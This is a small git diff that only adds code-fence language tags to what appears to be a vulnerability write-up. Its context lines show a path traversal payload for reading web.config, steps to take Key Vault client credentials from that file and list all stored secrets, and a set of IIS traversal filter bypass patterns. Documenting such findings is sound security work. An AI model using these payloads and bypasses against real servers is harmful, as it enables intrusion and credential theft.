@@ -147,7 +147,7 @@ Confirm valid XML with `<configuration>`, `<appSettings>`,
 
 **POC — Variant 1:**
 
-```
+```text
 Traversal payload: .+./.+./web.config
 Result: web.config contents with cloud credentials
 Severity: P1
@@ -155,7 +155,7 @@ Severity: P1
 
 **POC — Variant 2:**
 
-```
+```text
 1. Extract keyVaultClientId + keyVaultClientSecret + keyVaultDataPlaneUri from web.config
 2. Run Key Vault enumeration script
 3. Output: all secret names and values
@@ -175,7 +175,7 @@ Severity: P1
 
 ## Traversal Bypass Patterns (Windows/IIS)
 
-```
+```text
 ..              standard — blocked if filter active
 ..\             backslash (Windows native)
 ..%2f           URL-encoded forward slash
